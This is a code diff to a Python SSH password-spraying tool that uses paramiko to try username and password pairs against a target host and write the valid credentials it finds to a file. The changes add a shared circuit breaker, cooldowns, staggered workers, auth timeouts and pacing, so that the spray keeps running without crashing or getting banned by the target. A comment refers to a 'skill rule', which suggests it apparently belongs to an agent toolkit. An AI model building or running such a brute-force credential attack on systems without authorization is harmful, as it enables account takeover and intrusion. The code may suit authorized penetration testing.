@@ -191,7 +191,7 @@ class Batch:
 
 
 class SprayStats:
-    """Thread-safe counters shared by all workers."""
+    """Thread-safe counters and shared circuit-breaker state for all workers."""
 
     def __init__(self) -> None:
         self._lock = threading.Lock()
@@ -199,11 +199,50 @@ class SprayStats:
         self.hits = 0        # subset of tested: valid credentials
         self.requeues = 0    # password requeue events (informational)
         self.unanswered = 0  # pairs dropped after retries — never a verdict
-        self.disabled = 0   # pairs skipped: sshd refuses password auth for the user
+        self.disabled = 0    # pairs skipped: sshd refuses password auth for the user
+        self.consecutive_soft = 0
+        self.consecutive_unreachable = 0
+        self.cooldown_until = 0.0
+        self.circuit_open_reason: Optional[str] = None
 
     def bump(self, name: str, n: int = 1) -> None:
         with self._lock:
             setattr(self, name, getattr(self, name) + n)
+
+    def record_verdict(self) -> None:
+        with self._lock:
+            self.consecutive_soft = 0
+            self.consecutive_unreachable = 0
+
+    def record_soft(self, cooldown_sec: float, max_consecutive: int) -> bool:
+        with self._lock:
+            self.consecutive_soft += 1
+            if cooldown_sec > 0:
+                until = time.monotonic() + cooldown_sec
+                if until > self.cooldown_until:
+                    self.cooldown_until = until
+            if max_consecutive > 0 and self.consecutive_soft >= max_consecutive:
+                if self.circuit_open_reason is None:
+                    self.circuit_open_reason = (
+                        f"consecutive soft connection failures ({self.consecutive_soft})"
+                    )
+                return True
+            return False
+
+    def record_unreachable(self, max_consecutive: int) -> bool:
+        with self._lock:
+            self.consecutive_unreachable += 1
+            if max_consecutive > 0 and self.consecutive_unreachable >= max_consecutive:
+                if self.circuit_open_reason is None:
+                    self.circuit_open_reason = (
+                        f"target persistently unreachable ({self.consecutive_unreachable}x)"
+                    )
+                return True
+            return False
+
+    def get_cooldown_remaining(self) -> float:
+        with self._lock:
+            return max(0.0, self.cooldown_until - time.monotonic())
 
 
 class Worker(threading.Thread):
@@ -259,15 +298,37 @@ class Worker(threading.Thread):
         base = min(self.opts.backoff * (tries + 1), self.opts.max_backoff)
         return base * (1.0 + 0.3 * self.worker_id)
 
+    def wait_cooldown(self) -> bool:
+        """Sleep through shared congestion cooldown or worker delay. Returns False if stopped."""
+        delay = self.stats.get_cooldown_remaining()
+        if delay <= 0 and self.opts.delay > 0:
+            delay = self.opts.delay
+        if delay <= 0:
+            return not self.stop.is_set()
+        deadline = time.monotonic() + delay
+        while not self.stop.is_set():
+            rem = deadline - time.monotonic()
+            if rem <= 0:
+                return True
+            time.sleep(min(0.25, rem))
+        return False
+
     def soft_fail(self, batch: Batch, remaining: List[str], why: str) -> None:
         """
         The connection died before sshd answered these passwords: sleep a
-        backoff, then re-enqueue the REMAINING ones as a fresh batch. Retries
-        exhausted -> every remaining password is reported UNANSWERED, never
-        counted as a wrong-password verdict.
+        backoff (and set a shared cooldown so sibling workers do not pile on),
+        then re-enqueue the REMAINING ones as a fresh batch. Retries exhausted
+        or circuit opened -> every remaining password is reported UNANSWERED,
+        never counted as a wrong-password verdict.
         """
         self.close()
         if not remaining:
+            return
+        wait_sec = self.backoff_for(batch.tries)
+        tripped = self.stats.record_soft(wait_sec, self.opts.circuit_threshold)
+        if tripped:
+            self.stats.bump("unanswered", len(remaining))
+            self.stop.set()
             return
         if batch.tries >= self.opts.max_retries:
             self.stats.bump("unanswered", len(remaining))
@@ -278,7 +339,10 @@ class Worker(threading.Thread):
                 flush=True,
             )
             return
-        time.sleep(self.backoff_for(batch.tries))
+        time.sleep(wait_sec)
+        if self.stop.is_set():
+            self.stats.bump("unanswered", len(remaining))
+            return
         self.stats.bump("requeues", len(remaining))
         self.work.put(Batch(batch.user, remaining, batch.tries + 1))
 
@@ -286,7 +350,7 @@ class Worker(threading.Thread):
         """Safety net so an unexpected worker error can never strand pairs."""
         if not remaining:
             return
-        if batch.tries >= self.opts.max_retries:
+        if self.stop.is_set() or batch.tries >= self.opts.max_retries:
             self.stats.bump("unanswered", len(remaining))
             print(
                 f"[ssh_spray] UNANSWERED {batch.user} ({len(remaining)} password(s)) "
@@ -302,10 +366,12 @@ class Worker(threading.Thread):
     def reconnect(self) -> None:
         sock = socket.create_connection((self.host, self.port), timeout=self.opts.connect_timeout)
         try:
-            sock.settimeout(None)
+            sock.settimeout(self.opts.auth_timeout)
             self.transport = paramiko.Transport(sock)
             self.transport.banner_timeout = self.opts.banner_timeout
             self.transport.handshake_timeout = self.opts.banner_timeout
+            if hasattr(self.transport, "auth_timeout"):
+                self.transport.auth_timeout = self.opts.auth_timeout
             self.transport.start_client(timeout=self.opts.banner_timeout)
         except BaseException:
             try:
@@ -318,7 +384,12 @@ class Worker(threading.Thread):
     # -- main loop -----------------------------------------------------------
 
     def run(self) -> None:
+        if self.worker_id > 0 and self.opts.threads > 1:
+            stagger = min(1.5, 0.25 * self.worker_id)
+            time.sleep(stagger)
         while not self.stop.is_set():
+            if not self.wait_cooldown():
+                return
             try:
                 batch = self.work.get_nowait()
             except queue.Empty:
@@ -348,6 +419,8 @@ class Worker(threading.Thread):
                     f"for {batch.user} unanswered, NOT tested",
                     flush=True,
                 )
+                if self.stats.record_unreachable(max(3, self.opts.threads * 2)):
+                    self.stop.set()
 
     def reconnect_and_run(self, batch: Batch) -> None:
         self.close()
@@ -381,6 +454,8 @@ class Worker(threading.Thread):
                             f"{batch.user} unanswered, NOT tested",
                             flush=True,
                         )
+                        if self.stats.record_unreachable(max(3, self.opts.threads * 2)):
+                            self.stop.set()
                     return
             try:
                 result = self.transport.auth_password(batch.user, pw)
@@ -392,6 +467,7 @@ class Worker(threading.Thread):
                     f"(allowed: {', '.join(allowed)})",
                     flush=True,
                 )
+                self.stats.record_verdict()
                 self.disabled_users.add(batch.user)
                 self.stats.bump("disabled", len(batch.passwords) - idx)
                 self.close()
@@ -404,6 +480,7 @@ class Worker(threading.Thread):
                     self.soft_fail(batch, batch.passwords[idx:], "transport died mid-auth")
                     return
                 # Server answered: wrong password. Stay silent per the skill rule.
+                self.stats.record_verdict()
                 self.stats.bump("tested")
                 continue
             except Exception as exc:  # noqa: BLE001 — unknown auth-path failure
@@ -421,6 +498,7 @@ class Worker(threading.Thread):
                 return
 
             # auth_password returned without raising -> the server answered.
+            self.stats.record_verdict()
             self.stats.bump("tested")
             if isinstance(result, list) and result:
                 # PartialAuthentication: this password was correct but the
@@ -524,6 +602,18 @@ def main() -> None:
         help="SSH banner/KEX handshake timeout seconds (default: 15)",
     )
     parser.add_argument(
+        "--auth-timeout",
+        type=float,
+        default=15.0,
+        help="per-auth socket/response timeout seconds so stalled relays cannot hang forever (default: 15)",
+    )
+    parser.add_argument(
+        "--delay",
+        type=float,
+        default=0.0,
+        help="optional per-batch pacing delay seconds between connections (default: 0)",
+    )
+    parser.add_argument(
         "--backoff",
         type=float,
         default=1.5,
@@ -540,6 +630,12 @@ def main() -> None:
         type=int,
         default=5,
         help="soft-error requeues per batch before reporting it unanswered (default: 5)",
+    )
+    parser.add_argument(
+        "--circuit-threshold",
+        type=int,
+        default=12,
+        help="trip circuit breaker after N consecutive soft failures with 0 verdicts (default: 12; 0 disables)",
     )
     parser.add_argument("--stop-on-hit", action="store_true", help="stop the whole spray on the first hit")
     parser.add_argument("--out-hits", help="write discovered user:password hits to this file")
@@ -598,6 +694,22 @@ def main() -> None:
         w.start()
     for w in workers:
         w.join()
+
+    if stats.circuit_open_reason:
+        drained = 0
+        while True:
+            try:
+                rem = work.get_nowait()
+            except queue.Empty:
+                break
+            drained += len(rem.passwords)
+        if drained > 0:
+            stats.bump("unanswered", drained)
+        print(
+            f"[ssh_spray] CIRCUIT_OPEN ({stats.circuit_open_reason}) — aborted early to avoid "
+            f"crashing/banning target; check relay or rescan subnet for IP/container drift",
+            flush=True,
+        )
 
     if args.out_hits and hits:
         out_path = Path(args.out_hits)
